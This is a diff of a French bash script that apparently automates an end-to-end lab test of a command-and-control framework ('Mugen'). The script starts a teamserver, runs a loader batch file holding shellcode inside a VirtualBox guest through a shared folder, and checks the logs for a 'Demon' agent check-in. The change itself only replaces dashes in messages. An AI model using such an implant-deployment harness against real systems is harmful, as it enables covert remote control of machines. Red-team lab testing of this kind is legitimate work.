@@ -35,7 +35,7 @@ fi
 cp -f "$TL" "$SHARE/testloader.exe"
 
 if ss -tlnp 2>/dev/null | grep -q ":$HTTP_PORT "; then
-  echo "[*] Port $HTTP_PORT déjà utilisé — suppose teamserver actif."
+  echo "[*] Port $HTTP_PORT déjà utilisé - suppose teamserver actif."
 else
   echo "[*] Démarrage teamserver (profil lab)..."
   if pgrep -f "mugen.*server.*mugen-win-lab" >/dev/null 2>&1; then
@@ -84,7 +84,7 @@ run_gc() {
 CMD='net use X: \\\\vboxsvr\\xayah && X:\\run-mugen-demon-lab.bat'
 echo "[*] Lancement shellcode dans la VM..."
 if ! run_gc "$CMD" 2>/dev/null; then
-  echo "[!] guestcontrol échoué — exécute run-mugen-demon-lab.bat manuellement (partage xayah)."
+  echo "[!] guestcontrol échoué - exécute run-mugen-demon-lab.bat manuellement (partage xayah)."
 fi
 
 echo "[*] Attente check-in Demon (90s)..."
@@ -103,7 +103,7 @@ if [[ -f "$LOG" ]] && grep -qiE 'registered a new agent|New demon|check-in' "$LO
   grep -iE 'New demon|registered|Agent|Demon|session' "$LOG" | tail -20 || true
   date -Iseconds >"$MARKER"
   echo OK >"$MARKER"
-  echo "[+] E2E probablement OK — voir client Mugen ou $LOG"
+  echo "[+] E2E probablement OK - voir client Mugen ou $LOG"
   exit 0
 fi
 
